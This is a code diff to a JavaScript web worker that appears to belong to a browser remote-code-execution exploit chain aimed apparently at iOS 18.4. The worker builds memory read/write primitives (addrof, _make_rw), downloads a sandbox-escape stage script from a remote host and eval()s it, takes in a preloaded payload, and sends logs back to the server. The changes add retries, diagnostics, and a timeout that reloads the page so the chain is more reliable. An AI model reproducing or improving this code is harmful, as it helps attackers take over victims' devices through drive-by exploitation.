@@ -1,6 +1,7 @@
 var SERVER_LOG;
 let offsets;
 let MessageName;
+var _preloaded_pe_main = null;  // 主页面预获取的 pe_main.js 数据
 
 // Debug: confirm worker is executing
 try { self.postMessage({type:'debug', msg:'[WORKER] loaded!'}); } catch(e) {}
@@ -36,9 +37,11 @@ function print(x, reportError = false, dumphex = false) {
         obj.text = x
     }
     let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
-    const xhr = new XMLHttpRequest();
-    xhr.open("GET", host + "/log.html?" + req , false);
-    xhr.send(null);
+    try {
+        const xhr = new XMLHttpRequest();
+        xhr.open("GET", host + "/log.html?" + req , false);
+        xhr.send(null);
+    } catch(e) {}
 }
   function getJS(fname,method = 'POST') 
   {
@@ -9453,9 +9456,10 @@ const device_chipset = {
         setup_stage2_prim();
     } catch (e) {
         if (e instanceof TryAgainError) {
-            print('failed _make_rw ... retry');
+            print('failed _make_rw ... retry (TryAgainError)');
         } else {
-            throw e;
+            print('failed _make_rw ... retry (other: ' + e + ')');
+            throw new TryAgainError();
         }
     }
     return p_rce;
@@ -9637,11 +9641,6 @@ async function main() {
     const data = e.data;
     try { self.postMessage({type:'debug', msg:'[WORKER] onmessage received: ' + data.type}); } catch(e2) {}
     switch (data.type) {
-      case 'stage1_rce':
-        {
-          try { self.postMessage({type:'debug', msg:'[WORKER] stage1_rce handler entered'}); } catch(e2) {}
-          break;
-        }
       case 'dlopen_workers_prepared':
         {
           print("dlopen prepared from worker");
@@ -10183,10 +10182,13 @@ async function main() {
           const rce_end = Date.now();
           log(`-`.repeat(0x28));
           try {
-                const sbx0_script = getJS('/sbx0_main_18.4.js');
+                const sbx0_script = getJS('/sbx0_main_18.4.js?v=' + Date.now());
+                print(`[DIAG] sbx0 loaded, len=${sbx0_script?sbx0_script.length:'null'}`);
                 log("after get js");
                 eval(sbx0_script);
+                print(`[DIAG] sbx0 eval completed`);
         } catch (e) {
+            print(`[DIAG] sbx0 eval ERROR: ${e}`);
             log(btoa(e));
         }
           fcall_close();
@@ -10201,17 +10203,33 @@ async function main() {
           slow_fcall_resolve(p.slowFcallResult[0]);
           break;
         }
+      case 'pe_main_data':
+        {
+          _preloaded_pe_main = data.data;
+          print("[WORKER] pe_main_data received, len=" + (_preloaded_pe_main ? _preloaded_pe_main.length : 'null'));
+          break;
+        }
       case 'stage1_rce':
         {
             host = data.desiredHost;
             SERVER_LOG = data.SERVER_LOG;
             print("inside stage1_rce from worker");
+            // 超时机制：如果 main() 卡住超过 30 秒，通知主页面重载
+            let _exploit_timeout = setTimeout(() => {
+              print("EXPLOIT TIMEOUT - requesting page reload");
+              self.postMessage({type: 'redirect'});
+            }, 30000);
             main().then((p_temp) => {
+              clearTimeout(_exploit_timeout);
               if(!p_temp.addrof)
               {
                 print("Failed rce, retrying if possible");
                 main();
               }
+            }).catch((err) => {
+              clearTimeout(_exploit_timeout);
+              print("main() error: " + err);
+              self.postMessage({type: 'redirect'});
             });
             break;
         }
